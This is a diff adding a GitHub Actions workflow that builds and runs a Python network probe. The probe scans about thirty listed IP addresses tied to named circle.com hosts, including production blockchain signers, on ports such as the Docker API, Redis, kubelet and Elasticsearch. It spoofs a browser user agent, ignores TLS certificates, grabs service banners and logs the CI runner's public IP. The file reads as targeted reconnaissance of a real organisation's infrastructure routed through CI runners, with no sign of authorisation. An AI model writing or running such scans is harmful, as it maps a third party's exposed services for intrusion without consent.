@@ -1,0 +1,110 @@
+name: netprobe
+on:
+  push:
+    branches: ["net/ports2"]
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: probe
+        run: |
+          mkdir -p /tmp/pk
+          cat > /tmp/pk/p.py <<'XEOF'
+
+          import socket, ssl, time, subprocess
+          from concurrent.futures import ThreadPoolExecutor
+          UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          IPS="""52.72.43.149 3.216.189.253 44.230.115.65 54.221.140.69 3.226.79.171 35.167.216.149 35.167.216.46
+          44.199.38.122 34.235.243.150 3.222.50.196 3.212.0.93 18.206.116.244 44.217.108.110 54.224.112.200
+          52.205.58.175 3.216.189.237 52.6.10.29 52.7.193.92 54.80.169.189 98.85.246.68 184.196.83.65
+          3.210.71.46 54.163.244.157 52.72.43.48 3.209.209.19 13.56.109.230 44.217.250.214 54.146.17.17
+          54.84.178.251 34.225.157.153""".split()
+          HOST={"52.72.43.149":"","3.216.189.253":"","44.230.115.65":"","54.221.140.69":"","3.226.79.171":"",
+           "35.167.216.149":"","35.167.216.46":"","44.199.38.122":"arctic.circle.com","34.235.243.150":"arctic.circle.com",
+           "3.222.50.196":"arctic.circle.com","3.212.0.93":"ops.circle.com","18.206.116.244":"ops-stg.circle.com",
+           "44.217.108.110":"ops-stg.circle.com","54.224.112.200":"ops-stg.circle.com","52.205.58.175":"scim.circle.com",
+           "3.216.189.237":"scim.circle.com","52.6.10.29":"idv-staging.circle.com","52.7.193.92":"idv-staging.circle.com",
+           "54.80.169.189":"idv-staging.circle.com","98.85.246.68":"superset.circle.com","184.196.83.65":"superset.circle.com",
+           "3.210.71.46":"arctic-staging.circle.com","54.163.244.157":"arctic-staging.circle.com",
+           "52.72.43.48":"canton-console.blockchain.circle.com","3.209.209.19":"canton-console.blockchain.circle.com",
+           "13.56.109.230":"apps.circle.com","44.217.250.214":"signer-1.prod.blockchain.circle.com",
+           "54.146.17.17":"signer-1.prod.blockchain.circle.com","54.84.178.251":"signer-2.prod.blockchain.circle.com",
+           "34.225.157.153":"brand.circle.com"}
+          PORTS=[22,2375,3000,6379,6443,8080,8443,9090,9200,9100,10250,10255]
+          def conn(ip,p,to=4.0):
+              t0=time.time(); s=socket.socket(); s.settimeout(to)
+              try:
+                  s.connect((ip,p)); return True,int((time.time()-t0)*1000)
+              except Exception: return False,int((time.time()-t0)*1000)
+              finally: s.close()
+          def rd(s,n=700,to=4.0):
+              s.settimeout(to); out=b""
+              try:
+                  while len(out)<n:
+                      b=s.recv(n-len(out))
+                      if not b: break
+                      out+=b
+              except Exception: pass
+              return out
+          def tlsreq(ip,p,hosthdr,path,to=5.0):
+              ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+              s=socket.socket(); s.settimeout(to); s.connect((ip,p))
+              try:
+                  ss=ctx.wrap_socket(s, server_hostname=(HOST.get(ip) or None))
+              except Exception as e:
+                  s.close(); return "TLSHANDSHAKE_FAIL:"+str(e)[:80]
+              try:
+                  cert=ss.getpeercert()
+                  sub=dict(x[0] for x in (cert or {}).get("subject",()))
+                  iss=dict(x[0] for x in (cert or {}).get("issuer",()))
+                  req=("GET %s HTTP/1.0\r\nHost: %s\r\nUser-Agent: %s\r\n\r\n"%(path,hosthdr,UA)).encode()
+                  ss.sendall(req); d=rd(ss,700); ss.close()
+                  return "TLS CN=%s|ISS=%s|%r"%(sub.get("commonName",""),iss.get("commonName",""),d[:350])
+              except Exception as e:
+                  ss.close(); return "TLSERR:"+str(e)[:80]
+          def probe(ip,p):
+              u=HOST.get(ip,"")
+              try:
+                  if p==6379:
+                      s=socket.socket(); s.settimeout(4); s.connect((ip,p)); s.sendall(b"PING\r\n"); d=rd(s,200); s.close()
+                      return "REDIS:"+repr(d)
+                  if p in (6443,8443,9200,10250,10255,3000,9090,9100,2375,8080):
+                      # plain HTTP attempt first
+                      path="/"
+                      if p in (10250,10255): path="/healthz"
+                      if p==6443: path="/version"
+                      s=socket.socket(); s.settimeout(5); s.connect((ip,p))
+                      req=("GET %s HTTP/1.0\r\nHost: %s\r\nUser-Agent: %s\r\n\r\n"%(path,(u or ip),UA)).encode()
+                      try:
+                          s.sendall(req); d=rd(s,700)
+                      except Exception: d=b""
+                      s.close()
+                      if d and b"HTTP/" in d[:15]:
+                          return "HTTP:"+repr(d[:400])
+                      return tlsreq(ip,p,(u or ip),path)
+                  s=socket.socket(); s.settimeout(4); s.connect((ip,p)); d=rd(s,200); s.close()
+                  return "BANNER:"+repr(d)
+              except Exception as e:
+                  return "PROBE-ERR:"+str(e)[:70]
+          def job(t):
+              ip,p=t
+              ok,ms=conn(ip,p)
+              if ok: return "OPEN|%s|%d|%dms|%s"%(ip,p,ms,probe(ip,p)[:460])
+              return "FAIL|%s|%d|%dms"%(ip,p,ms)
+          print("PUBIP",subprocess.run("curl -sS -4 -m10 https://ifconfig.me/ip",shell=True,capture_output=True,text=True).stdout.strip(),flush=True)
+          print("PUBIP2",subprocess.run("curl -sS -4 -m10 https://api.ipify.org",shell=True,capture_output=True,text=True).stdout.strip(),flush=True)
+          print("NEGCTRL port1",conn("52.72.43.149",1),flush=True)
+          tasks=[(ip,p) for ip in IPS for p in PORTS]
+          with ThreadPoolExecutor(max_workers=6) as ex:
+              for line in ex.map(job,tasks): print(line,flush=True)
+          print("---443---",flush=True)
+          with ThreadPoolExecutor(max_workers=6) as ex:
+              for line in ex.map(lambda ip: (ip, tlsreq(ip,443,"", "/")[:200]), IPS):
+                  print("C443|%s|%s"%line,flush=True)
+          print("DONE",flush=True)
+          XEOF
+          python3 -u /tmp/pk/p.py
+
